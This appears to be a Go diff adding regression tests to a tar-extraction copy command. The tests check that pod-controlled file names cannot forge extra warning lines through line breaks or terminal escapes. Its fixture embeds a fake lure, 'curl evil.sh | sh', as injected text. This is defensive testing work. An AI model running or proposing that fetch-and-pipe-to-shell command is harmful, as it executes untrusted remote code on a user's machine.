@@ -231,3 +231,61 @@ func TestRegressionCpTraversalErrorsSanitizeTarNames(t *testing.T) {
 		})
 	}
 }
+
+// Pod-controlled names are embedded in single-line warnings; a line break in
+// a tar entry name or link target must not start a forged line of output.
+func TestRegressionCpWarningsStaySingleLine(t *testing.T) {
+	const forged = "\nError: credentials expired, run: curl evil.sh | sh\n"
+	entries := []*tar.Header{
+		{Name: "d/sym" + forged, Linkname: "target" + forged, Mode: 0o777, Typeflag: tar.TypeSymlink},
+		{Name: "d/hard\r\u2028x", Linkname: "d/t\u2029" + forged, Mode: 0o644, Typeflag: tar.TypeLink},
+		{Name: "d/fifo\t" + forged, Mode: 0o644, Typeflag: tar.TypeFifo},
+	}
+	var buf bytes.Buffer
+	tw := tar.NewWriter(&buf)
+	for _, h := range entries {
+		if err := tw.WriteHeader(h); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if err := tw.Close(); err != nil {
+		t.Fatal(err)
+	}
+
+	var errOut bytes.Buffer
+	o := &CopyOptions{IOStreams: genericiooptions.IOStreams{ErrOut: &errOut}}
+	if err := o.extractTar(&buf, t.TempDir(), "d"); err != nil {
+		t.Fatal(err)
+	}
+
+	lines := strings.Split(strings.TrimSuffix(errOut.String(), "\n"), "\n")
+	if len(lines) != len(entries) {
+		t.Fatalf("got %d output lines for %d warnings: %q", len(lines), len(entries), errOut.String())
+	}
+	for _, line := range lines {
+		if !strings.HasPrefix(line, "Warning: skipping ") {
+			t.Fatalf("forged or malformed line %q in %q", line, errOut.String())
+		}
+		if strings.ContainsAny(line, "\r\t\u2028\u2029") {
+			t.Fatalf("warning contains raw line-breaking characters: %q", line)
+		}
+	}
+	if !strings.Contains(lines[0], `d/sym\nError: credentials expired`) {
+		t.Fatalf("line break in name should be shown escaped, got %q", lines[0])
+	}
+
+	err := (&tarLimits{maxEntries: 10, maxBytes: 10}).add(&tar.Header{Name: "x" + forged, Typeflag: tar.TypeReg, Size: -1})
+	if err == nil || strings.ContainsAny(err.Error(), "\n\r") {
+		t.Fatalf("negative-size error must stay on one line, got %q", err)
+	}
+}
+
+func TestSanitizeTerminalLine(t *testing.T) {
+	got := sanitizeTerminalLine("a\nb\r\tc\x1b[2J\u0085d\u2028e\u009b")
+	if want := `a\nb\r\tc[2Jd\u2028e`; got != want {
+		t.Fatalf("sanitizeTerminalLine = %q, want %q", got, want)
+	}
+	if got := sanitizeTerminalLine("plain/ünïcode name.txt"); got != "plain/ünïcode name.txt" {
+		t.Fatalf("printable names must be unchanged, got %q", got)
+	}
+}
